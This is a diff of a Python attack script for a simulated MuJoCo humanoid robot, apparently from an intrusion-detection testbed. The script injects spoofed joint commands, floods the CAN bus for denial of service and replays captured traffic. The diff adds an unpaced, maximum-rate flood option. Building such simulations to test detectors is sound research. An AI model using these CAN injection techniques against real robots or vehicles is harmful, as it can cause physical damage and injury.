@@ -1,13 +1,13 @@
 #!/usr/bin/env python3
 """
-CAN attacks against the MuJoCo Damiao environment — the Damiao analogue of cyberattacks_module.py.
+CAN attacks against the MuJoCo Humanoid environment — the Humanoid analogue of cyberattacks_module.py.
 
 Run in its own terminal against an already-up environment (./mujoco_up.sh). Reads the shared bus
 config from .can_env automatically, same as the CARLA attack script finds vcan0.
 
-    python3 damiao_cyberattacks.py --attack spoof  --p-des 2.2      # fabrication: pull joint to target
-    python3 damiao_cyberattacks.py --attack dos                     # flood high-priority frames
-    python3 damiao_cyberattacks.py --attack replay --capture 2      # sniff 2s, then replay it
+    python3 humanoid_cyberattacks.py --attack spoof  --p-des 2.2      # fabrication: pull joint to target
+    python3 humanoid_cyberattacks.py --attack dos --hz 0              # flood as fast as possible
+    python3 humanoid_cyberattacks.py --attack replay --capture 2      # sniff 2s, then replay it
 
 Because the bridge drives physics from whatever is on the bus, spoof/replay visibly move the joint
 in the MuJoCo viewer; dos saturates the bus. mujoco_ids_monitor.py flags all three by cadence.
@@ -20,7 +20,7 @@ import can
 import cantools
 
 from can_transport import open_bus
-from damiao.protocol import JOINTS
+from humanoid.protocol import JOINTS
 
 REPO_DIR = os.path.dirname(os.path.abspath(__file__))
 
@@ -58,13 +58,14 @@ def replay(bus, db, args):
 
 
 def _flood(bus, frames, args):
-    period = 1.0 / args.hz
+    period = 1.0 / args.hz if args.hz > 0 else 0.0   # --hz 0 == max rate, no pacing
     sent, t0 = 0, time.perf_counter()
     try:
         while not args.duration or time.perf_counter() - t0 < args.duration:
             for fr in frames:
                 bus.send(fr); sent += 1
-            time.sleep(period)
+            if period:
+                time.sleep(period)
     except KeyboardInterrupt:
         pass
     print(f"\n[attack] sent {sent} frames")
@@ -76,8 +77,8 @@ ATTACKS = {"spoof": spoof, "dos": dos, "replay": replay}
 def main():
     ap = argparse.ArgumentParser(description=__doc__, formatter_class=argparse.RawDescriptionHelpFormatter)
     ap.add_argument("--attack", choices=ATTACKS, required=True)
-    ap.add_argument("--dbc", default=os.path.join(REPO_DIR, "data", "damiao.dbc"))
-    ap.add_argument("--hz", type=float, default=200.0, help="injection rate")
+    ap.add_argument("--dbc", default=os.path.join(REPO_DIR, "data", "humanoid.dbc"))
+    ap.add_argument("--hz", type=float, default=200.0, help="injection rate (0 = max rate, for DoS)")
     ap.add_argument("--duration", type=float, default=4.0, help="seconds (0 = until Ctrl+C)")
     ap.add_argument("--joint", default=JOINTS[0].name,
                     help=f"[spoof] target joint name (default {JOINTS[0].name})")
